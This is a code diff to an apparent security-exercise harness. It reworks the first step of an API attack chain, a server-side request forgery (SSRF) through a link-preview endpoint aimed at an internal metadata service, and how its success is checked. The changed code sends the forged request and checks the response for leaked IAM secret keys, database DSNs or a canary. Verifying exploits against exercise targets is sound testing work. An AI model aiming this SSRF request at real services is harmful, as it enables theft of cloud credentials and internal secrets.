@@ -48,15 +48,28 @@ def run_api_chain(base_url: str, exercise_run_id: str | None = None,
     owns = client is None
     client = client or httpx.Client(base_url=base_url, timeout=10.0)
     try:
-        # Step 1 — SSRF: ask the preview endpoint to fetch the internal metadata service.
+        # Step 1 — SSRF: ask the preview endpoint to fetch the internal metadata service. The oracle
+        # is value-independent (it does not need to know the deployment's canary string): an external
+        # control URL must come back internal=False, while the metadata URL must come back
+        # internal=True carrying an internal-only secret field (an IAM secret_key, a db_dsn, or the
+        # canary marker). This way the proof holds against any held-out target seed (R-CHN-01).
+        ext = tx.request("GET", f"{base_url}/api/link-preview?url=" +
+                         quote("https://example.com/", safe=""), client=client)
+        ext_internal = _json(ext).get("internal") is True
         url = f"{base_url}/api/link-preview?url=" + quote(_METADATA_URL, safe="")
         r = tx.request("GET", url, client=client)
-        ssrf_ok = canary in r.text  # oracle: the internal-only canary came back
+        body1 = _json(r).get("body", {}) if isinstance(_json(r).get("body", {}), dict) else {}
+        iam1 = body1.get("iam", {}) if isinstance(body1.get("iam", {}), dict) else {}
+        leaked_secret = bool(iam1.get("secret_key") or body1.get("db_dsn") or "canary" in body1
+                             or "canary" in iam1 or canary in r.text)
+        ssrf_ok = (_json(r).get("internal") is True) and leaked_secret and not ext_internal
         steps.append(Step(
             step=1, action="ssrf_internal_metadata", cwe_id="CWE-918", verified=ssrf_ok,
             oracle="canary_leak",
-            evidence=f"link-preview fetched {_METADATA_URL} and returned the internal canary; status {r.status_code}"
-            if ssrf_ok else f"internal canary not returned; status {r.status_code}",
+            evidence=(f"link-preview fetched {_METADATA_URL} and returned internal=True with an "
+                      f"internal-only secret field, while an external control returned internal=False; "
+                      f"status {r.status_code}")
+            if ssrf_ok else f"SSRF not proven (internal={_json(r).get('internal')}); status {r.status_code}",
             request={"method": "GET", "url": f"{base_url}/api/link-preview", "url_param": _METADATA_URL},
             mitre_technique_id="T1190"))
 
